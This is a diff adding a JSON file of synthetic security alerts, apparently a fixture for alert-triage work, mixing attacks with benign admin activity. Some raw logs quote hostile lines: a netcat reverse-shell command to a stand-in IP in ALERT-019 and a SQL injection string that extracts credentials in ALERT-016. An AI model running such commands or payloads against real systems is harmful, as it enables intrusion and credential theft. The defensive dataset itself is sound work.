@@ -1,0 +1,353 @@
+{
+  "alerts": [
+    {
+      "id": "ALERT-001",
+      "timestamp": "2026-04-02T09:28:44Z",
+      "source": "Proofpoint Email Gateway",
+      "alert_type": "PHISHING",
+      "severity": "HIGH",
+      "source_ip": "198.51.100.45",
+      "dest_ip": "10.0.50.44",
+      "username": "mwilson",
+      "hostname": "WS-MWILSON-PC",
+      "description": "Phishing email with malicious attachment 'Invoice_Q1_2026.docm' delivered to mwilson@corp.local. Sender: accounting@update-service-ms.com. Embedded macro downloads payload from https://phish-login.tk/payload.exe.",
+      "raw_log": "Apr 02 09:28:44 proofpoint[12345]: msg_id=<PF-20260402-001> from=<accounting@update-service-ms.com> to=<mwilson@corp.local> subject=\"Urgent: Invoice Q1 2026\" attachment=Invoice_Q1_2026.docm verdict=MALICIOUS score=98 action=DELIVERED",
+      "indicators": {
+        "domains": ["update-service-ms.com", "phish-login.tk"],
+        "urls": ["https://phish-login.tk/payload.exe"],
+        "hashes": ["e99a18c428cb38d5f260853678922e03"]
+      }
+    },
+    {
+      "id": "ALERT-002",
+      "timestamp": "2026-04-02T02:10:05Z",
+      "source": "Suricata IDS",
+      "alert_type": "BRUTE_FORCE",
+      "severity": "HIGH",
+      "source_ip": "203.0.113.66",
+      "dest_ip": "10.0.1.25",
+      "dest_port": 22,
+      "username": "admin",
+      "hostname": "DC-PRIMARY",
+      "description": "150 failed SSH login attempts from 203.0.113.66 targeting domain controller DC-PRIMARY (10.0.1.25) over 3 minutes. Multiple usernames attempted: admin, root, sysadmin, backup.",
+      "raw_log": "Apr 02 02:10:05 suricata[8742]: [1:2210052:2] ET SCAN SSH Brute Force Attempt [**] 203.0.113.66:44821 -> 10.0.1.25:22 Proto:TCP",
+      "indicators": {
+        "ips": ["203.0.113.66"]
+      }
+    },
+    {
+      "id": "ALERT-003",
+      "timestamp": "2026-04-02T03:14:00Z",
+      "source": "CrowdStrike Falcon",
+      "alert_type": "MALWARE",
+      "severity": "CRITICAL",
+      "source_ip": "10.0.3.10",
+      "dest_ip": "192.0.2.99",
+      "hostname": "FIN-SERVER-03",
+      "description": "Ransomware activity detected on FIN-SERVER-03: 847 files renamed to .locked extension in /data/finance. Ransom note README_RESTORE.txt dropped. Shadow copies deleted via vssadmin. Outbound C2 connection to 192.0.2.99.",
+      "raw_log": "Apr 02 03:14:00 falcon[proc]: Detection: Ransomware.LockBit3 PID=4421 SHA256=a3f2c8d1e4b5a6f7890123456789abcdef0123456789abcdef0123456789abcd files_affected=847 C2=192.0.2.99:443",
+      "indicators": {
+        "ips": ["192.0.2.99"],
+        "hashes": ["a3f2c8d1e4b5a6f7890123456789abcdef0123456789abcdef0123456789abcd"]
+      }
+    },
+    {
+      "id": "ALERT-004",
+      "timestamp": "2026-04-02T23:45:10Z",
+      "source": "Palo Alto NGFW",
+      "alert_type": "DATA_EXFIL",
+      "severity": "CRITICAL",
+      "source_ip": "10.0.2.15",
+      "dest_ip": "192.0.2.99",
+      "dest_port": 443,
+      "username": "dbadmin",
+      "hostname": "DB-PROD-01",
+      "description": "Anomalous large outbound data transfer: 3.4 GB exfiltrated from database server DB-PROD-01 to known C2 server 192.0.2.99 over HTTPS. Transfer occurred during off-hours (23:45 UTC). DLP triggered on sensitive data patterns.",
+      "raw_log": "Apr 02 23:45:10 pan_fw[threat]: THREAT,end,2026/04/02 23:45:10,10.0.2.15,192.0.2.99,0.0.0.0,0.0.0.0,DataExfil-C2,dbadmin,dbadmin,ssl,vsys1,Trust,Untrust,ae1,ae2,Syslog,2026/04/02 23:45:10,145233,1,52431,443,0,0,0x2000,tcp,alert,\"data-exfiltration\",3489660928,947235,any,any",
+      "indicators": {
+        "ips": ["192.0.2.99"]
+      }
+    },
+    {
+      "id": "ALERT-005",
+      "timestamp": "2026-04-02T14:22:00Z",
+      "source": "Microsoft Defender for Endpoint",
+      "alert_type": "INTRUSION",
+      "severity": "HIGH",
+      "source_ip": "10.0.50.101",
+      "dest_ip": "10.0.1.25",
+      "username": "jsmith",
+      "hostname": "WS-JSMITH-PC",
+      "description": "Lateral movement detected: user jsmith RDP'd from workstation 10.0.50.101 to domain controller 10.0.1.25, then to database server 10.0.2.15 and payment server 10.0.3.10 within 6 minutes. This is inconsistent with jsmith's normal access patterns.",
+      "raw_log": "Apr 02 14:22:00 defender[alert]: AdvancedHunting LateralMovement User=jsmith SrcHost=WS-JSMITH-PC Targets=[DC-PRIMARY,DB-PROD-01,PCI-APP-01] Protocol=RDP TimeSpan=360s",
+      "indicators": {
+        "ips": ["10.0.50.101", "10.0.1.25", "10.0.2.15", "10.0.3.10"]
+      }
+    },
+    {
+      "id": "ALERT-006",
+      "timestamp": "2026-04-02T10:00:05Z",
+      "source": "Infoblox DNS Firewall",
+      "alert_type": "DATA_EXFIL",
+      "severity": "HIGH",
+      "source_ip": "10.0.50.77",
+      "dest_ip": "198.51.100.78",
+      "hostname": "WS-RJONES-PC",
+      "description": "DNS tunneling detected: host 10.0.50.77 generated 312 unique high-entropy TXT record queries to data-drop.cc in 60 seconds. Base64-encoded subdomains suggest covert data exfiltration channel.",
+      "raw_log": "Apr 02 10:00:05 infoblox[dns]: RPZ-PASSTHRU query[TXT] aGVsbG8gd29ybGQ.data-drop.cc from 10.0.50.77 — entropy=4.8 unique_subdomains=312/60s",
+      "indicators": {
+        "ips": ["198.51.100.78"],
+        "domains": ["data-drop.cc"]
+      }
+    },
+    {
+      "id": "ALERT-007",
+      "timestamp": "2026-04-02T08:15:00Z",
+      "source": "Zscaler Cloud Proxy",
+      "alert_type": "MALWARE",
+      "severity": "HIGH",
+      "source_ip": "10.0.50.101",
+      "dest_ip": "198.51.100.23",
+      "username": "jsmith",
+      "hostname": "WS-JSMITH-PC",
+      "description": "Periodic C2 beacon detected: workstation 10.0.50.101 (jsmith) connecting to evil-c2-server.xyz:443 at regular 60-second intervals. TLS JA3 fingerprint matches known Cobalt Strike beacon.",
+      "raw_log": "Apr 02 08:15:00 zscaler[proxy]: action=ALLOWED url=evil-c2-server.xyz:443 user=jsmith src=10.0.50.101 dst=198.51.100.23 ja3=a0e9f5d64349fb13191bc781f81f42e1 beacon_interval=60s repeat_count=47",
+      "indicators": {
+        "ips": ["198.51.100.23"],
+        "domains": ["evil-c2-server.xyz"]
+      }
+    },
+    {
+      "id": "ALERT-008",
+      "timestamp": "2026-04-02T15:01:00Z",
+      "source": "Windows Security Event Log",
+      "alert_type": "INTRUSION",
+      "severity": "CRITICAL",
+      "source_ip": "10.0.1.25",
+      "dest_ip": "10.0.1.25",
+      "username": "jsmith",
+      "hostname": "DC-PRIMARY",
+      "description": "Privilege escalation on domain controller: user jsmith assigned SeDebugPrivilege, followed by execution of mimikatz.exe. Credential dumping suspected — LSASS memory access detected.",
+      "raw_log": "Apr 02 15:01:00 EventLog Security: EventID=4672 User=CORP\\jsmith Privileges=SeDebugPrivilege\nApr 02 15:02:30 EventLog Security: EventID=4688 User=CORP\\jsmith Process=C:\\Temp\\mimikatz.exe ParentProcess=cmd.exe",
+      "indicators": {
+        "hashes": ["5d41402abc4b2a76b9719d911017c592"]
+      }
+    },
+    {
+      "id": "ALERT-009",
+      "timestamp": "2026-04-02T11:00:00Z",
+      "source": "Suricata IDS",
+      "alert_type": "ANOMALY",
+      "severity": "MEDIUM",
+      "source_ip": "10.0.50.200",
+      "dest_ip": "10.0.1.25",
+      "username": "itadmin",
+      "hostname": "IT-ADMIN-WS",
+      "description": "Administrative RDP session from IT-Admin workstation (10.0.50.200) to domain controller DC-PRIMARY during business hours. PowerShell script execution detected — matches scheduled patch management activity.",
+      "raw_log": "Apr 02 11:00:00 suricata[9102]: [1:2024301:1] POLICY RDP Connection Detected 10.0.50.200:58231 -> 10.0.1.25:3389 Proto:TCP\nApr 02 11:05:00 EventLog: EventID=4688 Process=powershell.exe User=itadmin Cmdline=\"C:\\Scripts\\PatchMgmt.ps1\"",
+      "indicators": {
+        "ips": ["10.0.50.200", "10.0.1.25"]
+      }
+    },
+    {
+      "id": "ALERT-010",
+      "timestamp": "2026-04-02T14:00:00Z",
+      "source": "Nessus Vulnerability Scanner",
+      "alert_type": "ANOMALY",
+      "severity": "LOW",
+      "source_ip": "10.0.20.5",
+      "dest_ip": "10.0.0.1",
+      "username": "scanner-svc",
+      "hostname": "NESSUS-SCAN-01",
+      "description": "Scheduled weekly vulnerability scan initiated from Nessus scanner 10.0.20.5. Full audit policy covering 10.0.0.0/8 subnet. This is a recurring authorised scan running every Wednesday at 14:00 UTC.",
+      "raw_log": "Apr 02 14:00:00 nessus[scan]: Scan started policy=\"Full Audit\" targets=10.0.0.0/8 scanner=10.0.20.5 schedule=weekly user=scanner-svc",
+      "indicators": {
+        "ips": ["10.0.20.5"]
+      }
+    },
+    {
+      "id": "ALERT-011",
+      "timestamp": "2026-04-02T16:30:00Z",
+      "source": "Symantec DLP",
+      "alert_type": "POLICY_VIOLATION",
+      "severity": "MEDIUM",
+      "source_ip": "10.0.50.42",
+      "username": "hruser01",
+      "hostname": "HR-PC-042",
+      "description": "USB policy violation: SanDisk Ultra 64GB mass storage device connected to HR workstation HR-PC-042. File 'employee_salaries_2026.xlsx' (4.2 MB) copied to USB device. This violates the removable media policy for HR department systems.",
+      "raw_log": "Apr 02 16:30:00 dlp[agent]: USB_CONNECT device=SanDisk_Ultra_64GB serial=4C530001271008 host=HR-PC-042 user=hruser01\nApr 02 16:32:00 dlp[agent]: FILE_COPY src=C:\\HR\\employee_salaries_2026.xlsx dst=E:\\ size=4404019 user=hruser01 classification=CONFIDENTIAL",
+      "indicators": {}
+    },
+    {
+      "id": "ALERT-012",
+      "timestamp": "2026-04-02T07:45:22Z",
+      "source": "Cisco Umbrella",
+      "alert_type": "MALWARE",
+      "severity": "MEDIUM",
+      "source_ip": "10.0.50.88",
+      "dest_ip": "203.0.113.42",
+      "username": "tgarcia",
+      "hostname": "WS-TGARCIA-PC",
+      "description": "Workstation 10.0.50.88 attempted to connect to known cryptominer pool at cryptomine-pool.top. Connection was initially allowed before being blocked by DNS firewall. CPU utilization on host at 98%.",
+      "raw_log": "Apr 02 07:45:22 umbrella[dns]: BLOCKED query cryptomine-pool.top A from 10.0.50.88 category=Cryptomining user=tgarcia\nApr 02 07:44:00 edr[proc]: High CPU alert host=WS-TGARCIA-PC process=svchost.exe(sus) cpu=98%",
+      "indicators": {
+        "ips": ["203.0.113.42"],
+        "domains": ["cryptomine-pool.top"]
+      }
+    },
+    {
+      "id": "ALERT-013",
+      "timestamp": "2026-04-02T18:22:10Z",
+      "source": "AWS CloudTrail",
+      "alert_type": "ANOMALY",
+      "severity": "HIGH",
+      "source_ip": "198.51.100.101",
+      "dest_ip": "10.0.10.50",
+      "username": "aws-deploy-svc",
+      "hostname": "CLOUD-GATEWAY",
+      "description": "Unusual API activity: service account aws-deploy-svc made 45 DescribeInstances and 12 GetSecretValue calls from IP 198.51.100.101 (Vietnam). Normal activity for this account originates from US-East corporate IP range only.",
+      "raw_log": "Apr 02 18:22:10 cloudtrail[api]: EventName=GetSecretValue User=aws-deploy-svc SourceIP=198.51.100.101 Region=us-east-1 UserAgent=aws-cli/2.15.0 ErrorCode=None SecretId=prod/database/credentials",
+      "indicators": {
+        "ips": ["198.51.100.101"]
+      }
+    },
+    {
+      "id": "ALERT-014",
+      "timestamp": "2026-04-02T12:30:00Z",
+      "source": "CrowdStrike Falcon",
+      "alert_type": "MALWARE",
+      "severity": "LOW",
+      "source_ip": "10.0.50.33",
+      "username": "intern02",
+      "hostname": "WS-INTERN-02",
+      "description": "Potentially unwanted program (PUP) detected: Adware.BrowserHelper installed on intern workstation. Low-severity detection — likely bundled with free software download. No C2 communication observed.",
+      "raw_log": "Apr 02 12:30:00 falcon[detection]: Severity=LOW Type=PUP Name=Adware.BrowserHelper Path=C:\\Users\\intern02\\AppData\\Local\\BrowserHelper\\helper.dll Host=WS-INTERN-02 User=intern02",
+      "indicators": {}
+    },
+    {
+      "id": "ALERT-015",
+      "timestamp": "2026-04-02T09:55:30Z",
+      "source": "Microsoft 365 Security",
+      "alert_type": "PHISHING",
+      "severity": "MEDIUM",
+      "source_ip": "192.0.2.200",
+      "dest_ip": "10.0.50.15",
+      "username": "cfo-jdoe",
+      "hostname": "EXEC-JDOE-PC",
+      "description": "Spear-phishing attempt targeting CFO: email from spoofed board member address contains link to credential harvesting page. User has not clicked the link yet. Email subject: 'Board Meeting - Confidential Financial Review'.",
+      "raw_log": "Apr 02 09:55:30 m365[safelinks]: ThreatType=Phish Confidence=HIGH From=board.chair@update-service-ms.com To=cfo-jdoe@corp.local Subject=\"Board Meeting - Confidential Financial Review\" URL=https://phish-login.tk/board/meeting ClickStatus=NotClicked",
+      "indicators": {
+        "ips": ["192.0.2.200"],
+        "domains": ["update-service-ms.com", "phish-login.tk"],
+        "urls": ["https://phish-login.tk/board/meeting"]
+      }
+    },
+    {
+      "id": "ALERT-016",
+      "timestamp": "2026-04-02T04:12:00Z",
+      "source": "Palo Alto NGFW",
+      "alert_type": "INTRUSION",
+      "severity": "HIGH",
+      "source_ip": "203.0.113.88",
+      "dest_ip": "172.16.1.10",
+      "dest_port": 443,
+      "hostname": "WEB-DMZ-01",
+      "description": "Web application attack detected: SQL injection attempts against DMZ web server 172.16.1.10 from 203.0.113.88. Multiple payloads observed including UNION-based and time-based blind SQLi. WAF blocked 23 of 25 attempts.",
+      "raw_log": "Apr 02 04:12:00 pan_fw[threat]: THREAT,alert,SQLInjection,203.0.113.88,172.16.1.10,80,443,tcp,web-browsing,BLOCKED,\"' UNION SELECT username,password FROM users--\",severity=high,count=25,blocked=23",
+      "indicators": {
+        "ips": ["203.0.113.88"]
+      }
+    },
+    {
+      "id": "ALERT-017",
+      "timestamp": "2026-04-02T13:15:00Z",
+      "source": "Zscaler Cloud Proxy",
+      "alert_type": "POLICY_VIOLATION",
+      "severity": "LOW",
+      "source_ip": "10.0.50.55",
+      "username": "marketing01",
+      "hostname": "WS-MKT-01",
+      "description": "Shadow IT detected: marketing department user accessing unauthorised SaaS application (unauthorized-saas-app.io) for file sharing. Corporate data may be stored outside approved cloud services.",
+      "raw_log": "Apr 02 13:15:00 zscaler[proxy]: action=ALLOWED url=unauthorized-saas-app.io user=marketing01 category=CloudStorage risk=MEDIUM uploads=3 total_bytes=15728640",
+      "indicators": {}
+    },
+    {
+      "id": "ALERT-018",
+      "timestamp": "2026-04-02T01:30:00Z",
+      "source": "Elastic SIEM",
+      "alert_type": "BRUTE_FORCE",
+      "severity": "MEDIUM",
+      "source_ip": "203.0.113.15",
+      "dest_ip": "172.16.1.10",
+      "dest_port": 3389,
+      "hostname": "WEB-DMZ-01",
+      "description": "RDP brute-force attempt from 203.0.113.15 targeting DMZ web server. 85 failed login attempts over 10 minutes using common username wordlist. No successful authentication detected.",
+      "raw_log": "Apr 02 01:30:00 elastic[rule]: RDP_BRUTE_FORCE src=203.0.113.15 dst=172.16.1.10:3389 attempts=85 duration=600s usernames=[administrator,admin,user,test,guest] success=0",
+      "indicators": {
+        "ips": ["203.0.113.15"]
+      }
+    },
+    {
+      "id": "ALERT-019",
+      "timestamp": "2026-04-02T10:45:00Z",
+      "source": "Carbon Black",
+      "alert_type": "ANOMALY",
+      "severity": "MEDIUM",
+      "source_ip": "10.0.10.50",
+      "username": "devops03",
+      "hostname": "APP-SERVER-02",
+      "description": "Unusual process execution on application server: Python script spawned reverse shell to external IP. Process chain: cron -> python3 -> /bin/sh -> nc 198.51.100.23 4444. This does not match any known deployment scripts.",
+      "raw_log": "Apr 02 10:45:00 cb[proc]: Suspicious process chain detected host=APP-SERVER-02 user=devops03 chain=cron->python3->sh->nc args=\"nc -e /bin/sh 198.51.100.23 4444\" severity=MEDIUM",
+      "indicators": {
+        "ips": ["198.51.100.23"]
+      }
+    },
+    {
+      "id": "ALERT-020",
+      "timestamp": "2026-04-02T08:00:00Z",
+      "source": "Okta Identity",
+      "alert_type": "BRUTE_FORCE",
+      "severity": "HIGH",
+      "source_ip": "198.51.100.45",
+      "username": "admin-global",
+      "hostname": "OKTA-CLOUD",
+      "description": "Credential stuffing attack against Okta SSO: 500+ failed login attempts for admin-global account from distributed IP ranges over 30 minutes. Attack appears to use credential dump from recent third-party breach.",
+      "raw_log": "Apr 02 08:00:00 okta[auth]: FAILED_LOGIN user=admin-global src=198.51.100.45 reason=INVALID_CREDENTIALS attempt_count=523 unique_ips=12 duration=1800s geo=multiple_countries",
+      "indicators": {
+        "ips": ["198.51.100.45"]
+      }
+    },
+    {
+      "id": "ALERT-021",
+      "timestamp": "2026-04-02T11:30:00Z",
+      "source": "Splunk ES",
+      "alert_type": "ANOMALY",
+      "severity": "LOW",
+      "source_ip": "10.0.50.200",
+      "dest_ip": "10.0.20.5",
+      "username": "itadmin",
+      "hostname": "IT-ADMIN-WS",
+      "description": "IT administrator performed routine server maintenance: RDP to development server cluster, ran Windows Update, and executed monitoring scripts. All actions consistent with change ticket CHG-20260402-001.",
+      "raw_log": "Apr 02 11:30:00 splunk[notable]: User=itadmin Action=RDP_Session Targets=[10.0.20.5,10.0.20.6,10.0.20.7] Duration=45min Scripts=[WindowsUpdate.ps1,CheckDiskSpace.ps1] ChangeTicket=CHG-20260402-001",
+      "indicators": {
+        "ips": ["10.0.50.200", "10.0.20.5"]
+      }
+    },
+    {
+      "id": "ALERT-022",
+      "timestamp": "2026-04-02T06:22:00Z",
+      "source": "Fortinet FortiGate",
+      "alert_type": "INTRUSION",
+      "severity": "CRITICAL",
+      "source_ip": "203.0.113.88",
+      "dest_ip": "172.16.0.5",
+      "dest_port": 8443,
+      "hostname": "VPN-GATEWAY",
+      "description": "Exploitation attempt against VPN gateway: CVE-2024-21887 and CVE-2023-46805 chained exploit targeting Ivanti Connect Secure appliance at 172.16.0.5. Attacker IP 203.0.113.88 sent crafted HTTP request to /api/v1/totp/user-backup-code.",
+      "raw_log": "Apr 02 06:22:00 fortigate[ips]: attack_id=CVE-2024-21887 src=203.0.113.88 dst=172.16.0.5:8443 proto=HTTPS action=DETECTED severity=CRITICAL uri=/api/v1/totp/user-backup-code payload_match=true",
+      "indicators": {
+        "ips": ["203.0.113.88"]
+      }
+    }
+  ]
+}
